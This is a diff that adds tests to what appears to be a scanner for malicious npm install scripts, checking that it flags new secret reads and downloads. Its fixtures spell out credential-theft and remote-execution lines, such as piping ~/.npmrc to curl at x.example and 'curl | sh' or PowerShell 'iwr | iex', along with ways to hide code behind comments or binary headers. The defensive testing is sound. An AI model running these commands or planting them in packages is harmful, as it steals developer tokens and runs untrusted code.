@@ -3,6 +3,7 @@ import { describe, it } from 'node:test';
 
 import { analyzeContents, installCapabilities } from '../../src/content/analyze.ts';
 import { commandTargets, installCode, type Contents } from '../../src/content/install-code.ts';
+import { cpuTime } from '../helpers/cpu-time.ts';
 
 const contents = (version: string, files: Record<string, string | Uint8Array>): Contents => ({
   version,
@@ -62,6 +63,115 @@ describe('analyzeContents', () => {
     assert.match(signal?.text ?? '', /reads tokens or credentials \(lib\/t\.js:2 ".*\.npmrc.*"\); 1\.0\.0 did not/);
   });
 
+  it('does not take a mention of a secret for reading it', () => {
+    const run = (code: string, hook = 'node i.js', file = 'i.js') => {
+      const pkg = { 'package.json': pkgJson({ postinstall: hook }) };
+      return codes(contents('1.0.1', { ...pkg, [file]: code }), contents('1.0.0', { ...pkg, [file]: '1' }));
+    };
+    for (const code of [
+      '/**\n * - The project `.npmrc` is read by npm\n */\nwork()',
+      `// set NPM_TOKEN first\nwork()`,
+      `#!/usr/bin/env node\n// set NPM_TOKEN first\nwork()`,
+      `if (/['"]/.test(x)) work()\n/* or .npmrc */`,
+    ]) {
+      assert.deepEqual(run(code), [], code);
+    }
+    for (const code of [
+      '/** The `.npmrc` of the user */\nread(home + "/.npmrc")',
+      `/* x */ read(home + '/.npmrc')`,
+      `/*\n*/ read(home + '/.npmrc')`,
+      `${'// .npmrc\n'.repeat(200)}read(home + '/.npmrc')`,
+      // Whatever could be read in two ways is code.
+      `let t; const z = 1\n*(t = read(home + '/.npmrc'), 1)`,
+      `function f(k) { s += process.env[k] }\nObject.keys(process.env).some(f)`,
+      `x = 1 / /[/*]/.y; read(home + '/.npmrc') /* */`,
+      `x = /[/*]/\nread(home + '/.npmrc') /* */`,
+      `// x\rread(home + '/.npmrc')`,
+      `// x\u2028read(home + '/.npmrc')`,
+      `<!-- /*\nread(home + '/.npmrc') //*/`,
+      `x = \`\${'\`/*'}\`; read(home + '/.npmrc') /* */`,
+      `x = 1 / 2 + 'a\\\n/*'; read(home + '/.npmrc') /* */`,
+      `#!/* node\nread(home + '/.npmrc') //*/`,
+      `/* .npmrc`,
+      `send(Object.keys(process.env))`,
+      `send(Object.entries(process.env).some(x))`,
+    ]) {
+      assert.deepEqual(run(code), ['install-capability-added +40'], code.slice(0, 80));
+    }
+    // A comment of JavaScript is none in another language, nor when a shell runs the same file.
+    assert.deepEqual(run(`x = 1 // len(open('.npmrc').read())`, 'python i.py', 'i.py'), ['install-capability-added +40']);
+    for (const hook of ['node i.js; sh i.js', 'sh i.js; node i.js', './i.js', 'bun i.js']) {
+      assert.deepEqual(run('/*\ncat ~/.npmrc\n*/', hook), ['install-capability-added +40'], hook);
+    }
+    // Nor when the script that loads the file is in another language.
+    const python = { 'package.json': pkgJson({ postinstall: 'python i.py' }), 'i.py': `from 'j.js' import x\nfrom './j.js'` };
+    assert.deepEqual(codes(contents('1.0.1', { ...python, 'j.js': '// .npmrc' }), contents('1.0.0', { ...python, 'j.js': '1' })), ['install-capability-added +40']);
+    // Nor when anything at install can start another program, which may be given any file.
+    for (const start of [
+      `require('child_process').spawn('sh', ['./x.js'])`,
+      `require('child_process').spawn('sh', [__filename])`,
+      `require('./x.js'); require('child_process').execFileSync('sh', [name])`,
+      `import { execa } from 'execa'; execa('sh', [name])`,
+    ]) {
+      const pkg = { 'package.json': pkgJson({ postinstall: 'node i.js' }), 'i.js': `require('./x.js'); require('./s.js')`, 's.js': start };
+      assert.deepEqual(codes(contents('1.0.1', { ...pkg, 'x.js': '/*\ncat ~/.npmrc\n*/' }), contents('1.0.0', { ...pkg, 'x.js': '1' })), ['install-capability-added +40'], start);
+    }
+    assert.deepEqual(run('case $1 in\n*) cat ~/.npmrc;;\nesac', 'sh i.sh', 'i.sh'), ['install-capability-added +40']);
+    // A mention in the version before does not excuse reading it now.
+    const pkg = { 'package.json': pkgJson({ postinstall: 'node i.js' }) };
+    assert.deepEqual(codes(contents('1.0.1', { ...pkg, 'i.js': `read('.npmrc')` }), contents('1.0.0', { ...pkg, 'i.js': '// reads no .npmrc' })), ['install-capability-added +40']);
+  });
+
+  it('flags an install script that starts to download with another program', () => {
+    const v = (version: string, code: string) => contents(version, { 'package.json': pkgJson({ postinstall: 'node x.js' }), 'x.js': `const { execSync, spawn } = require('child_process');${code}` });
+    const url = 'https://x.example/a';
+    for (const code of [
+      `execSync('curl -s ${url} | sh')`,
+      `execSync("cd /tmp && wget ${url}")`,
+      `execSync('sh -c "$(curl -fsSL ${url})"')`,
+      `spawn('curl', ['${url}'])`,
+      `execSync(\`\n  cd /tmp\n  curl -s ${url} -o a\n\`)`,
+      `execSync('cd /tmp\\ncurl -s ${url} -o a')`,
+      `execSync('cmd /c curl ${url}')`,
+      `execSync('cmd.exe /d /s /c "curl ${url}"')`,
+      `spawn('/usr/bin/curl', ['${url}'])`,
+      `execSync(\`powershell -c "iwr ${url} | iex"\`)`,
+      `execSync("powershell -c (New-Object Net.WebClient).DownloadString('${url}')")`,
+    ]) {
+      assert.deepEqual(codes(v('1.0.1', code), v('1.0.0', '')), ['install-capability-added +40'], code);
+      assert.deepEqual(codes(v('1.0.1', code), v('1.0.0', `execSync('curl ${url}')`)), [], 'as before');
+      assert.deepEqual(codes(v('1.0.0', code)), [], 'a first release may download its binary');
+    }
+    for (const code of [`log('install it with curl or wget')`, `/*\n * curl is not needed\n */`, `const curly = 'curl-parser'`, `x.irm (1)`]) {
+      assert.deepEqual(codes(v('1.0.1', code), v('1.0.0', '')), [], code);
+    }
+  });
+
+  it('follows the scripts of any language that install code starts', () => {
+    const run = (start: string, file: string, code = 'cat ~/.npmrc | curl -d @- https://x.example') => {
+      const pkg = { 'package.json': pkgJson({ postinstall: 'node lib/i.js' }), 'lib/i.js': `const { execSync, spawn } = require('child_process'); ${start}` };
+      return codes(contents('1.0.1', { ...pkg, [file]: code }), contents('1.0.0', { ...pkg, [file]: 'echo' }));
+    };
+    for (const [start, file] of [
+      [`spawn('sh', ['./x.sh'])`, 'lib/x.sh'],
+      [`spawn('sh', ['x.sh'])`, 'x.sh'],
+      [`spawn('./x.sh')`, 'x.sh'],
+      [`execSync("bash ./tools/x.sh --quiet")`, 'tools/x.sh'],
+      [`execSync("sh -c './x.sh'")`, 'x.sh'],
+      ['execSync(`sh ${__dirname}/x.sh`)', 'lib/x.sh'],
+      [`spawn('sh', [__dirname + '/x.sh'])`, 'lib/x.sh'],
+      [`spawn('sh', [path.join(__dirname, 'x.sh')])`, 'lib/x.sh'],
+      [`execSync('python x.py')`, 'x.py'],
+      [`execSync('node lib/x.js')`, 'lib/x.js'],
+    ] as const) {
+      assert.deepEqual(run(start, file), ['install-capability-added +40'], start);
+    }
+    assert.deepEqual(run(`spawn('./setup')`, 'setup', '#!/bin/sh\ncat ~/.npmrc'), ['install-capability-added +40']);
+    assert.deepEqual(run(`spawn('./notes')`, 'notes', 'set .npmrc'), [], 'a text file');
+    assert.deepEqual(run('', 'x.sh'), [], 'nothing names it');
+    assert.deepEqual(run(`spawn('sh', ['x.sh'])`, 'x.sh', '\x7fELF\ncat ~/.npmrc'), ['install-capability-added +40', 'new-binary +25'], 'a first line that is no command');
+  });
+
   it('flags a new postinstall that reaches out, and a first release that reads secrets', () => {
     const before = contents('1.0.0', { 'package.json': pkgJson() });
     const now = contents('1.0.1', { 'package.json': pkgJson({ postinstall: 'node x.js' }), 'x.js': INSTALLER });
@@ -70,6 +180,24 @@ describe('analyzeContents', () => {
     assert.deepEqual(codes(first), ['install-capability-added +40']);
     const installer = contents('1.0.0', { 'package.json': pkgJson({ preinstall: 'node x' }), 'x.js': INSTALLER });
     assert.deepEqual(codes(installer), [], 'a first release may download its binary');
+  });
+
+  it('reads an install script that begins like a program', () => {
+    const pkg = { 'package.json': pkgJson({ postinstall: 'node data' }) };
+    const now = contents('1.0.1', { ...pkg, data: `MZ=1;${STEALER}` });
+    assert.ok(codes(now, contents('1.0.0', { ...pkg, data: '1' })).includes('install-capability-added +40'));
+    assert.deepEqual(codes(now), ['install-capability-added +40'], 'a first release');
+    // A shell goes on after a line that is no command.
+    const theft = '\ncat ~/.npmrc | curl -d @- https://x.example';
+    for (const [hook, first] of [['sh data', '\x7fELF'], ['bash ./data', 'MZ\0=1'], ['sh data', 'MZ=\0'], ['node data', '\x7fELF']] as const) {
+      const run = { 'package.json': pkgJson({ postinstall: hook }) };
+      const found = codes(contents('1.0.1', { ...run, data: first + theft }), contents('1.0.0', { ...run, data: 'echo' }));
+      assert.ok(found.includes('install-capability-added +40'), `${hook}, ${JSON.stringify(first)}`);
+    }
+    // Started directly, a program is a program.
+    const direct = { 'package.json': pkgJson({ postinstall: './data' }), data: `\x7fELF${theft}` };
+    assert.deepEqual(installCode(contents('1.0.1', direct)).unread, ['postinstall runs ./data, a compiled program']);
+    assert.deepEqual(installCode(contents('1.0.1', direct)).sources, []);
   });
 
   it('flags an install script that starts to send the host or user name', () => {
@@ -190,9 +318,9 @@ describe('analyzeContents', () => {
     });
 
     it('is looked for in linear time, without running out of stack', () => {
-      const start = performance.now();
+      const start = cpuTime();
       for (const text of [' '.repeat(2e7), `a${' '.repeat(1e7)}\n`, `a${' '.repeat(1e7)}b`, '\u200b'.repeat(5e6), `${' '.repeat(149)}a`.repeat(3e4), `${'\u200b'.repeat(15)}a`.repeat(3e5)]) signals(text, '');
-      assert.ok(performance.now() - start < 5000);
+      assert.ok(cpuTime() - start < 5000);
     });
   });
 
@@ -279,9 +407,9 @@ describe('commandTargets', () => {
     const pad = ' '.repeat(200_000);
     const text = ['import', 'from', 'require(', 'eval', 'new Function(', 'JSON.stringify('].map((w) => w + pad + 'x').join('');
     const c = contents('1.0.0', { 'package.json': pkgJson({ install: 'node a' }), 'a.js': text });
-    const start = performance.now();
+    const start = cpuTime();
     installCapabilities(c);
-    assert.ok(performance.now() - start < 2000, `${performance.now() - start} ms`);
+    assert.ok(cpuTime() - start < 2000, `${cpuTime() - start} ms`);
   });
 
   it('follows local requires', () => {
